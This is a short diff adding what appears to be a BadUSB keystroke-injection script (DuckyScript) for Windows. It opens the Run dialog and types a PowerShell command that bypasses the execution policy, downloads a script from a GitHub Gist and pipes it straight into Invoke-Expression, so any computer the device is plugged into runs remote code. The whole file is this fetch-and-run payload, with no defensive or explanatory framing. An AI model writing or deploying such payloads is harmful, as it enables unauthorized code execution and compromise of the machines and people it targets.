@@ -1,0 +1,8 @@
+REM Give Windows time after BadUSB enumeration
+DELAY 1200
+GUI r
+DELAY 600
+
+REM Run the raw Gist script in PowerShell
+STRING powershell -NoProfile -ExecutionPolicy Bypass -Command "irm 'https://gist.githubusercontent.com/stefano-flipper/709b1c5f36d22e699a9a6df60551188d/raw/6d43472d6ba657031ad559627d8e9e1f564c753f/script.ps1' | iex"
+ENTER
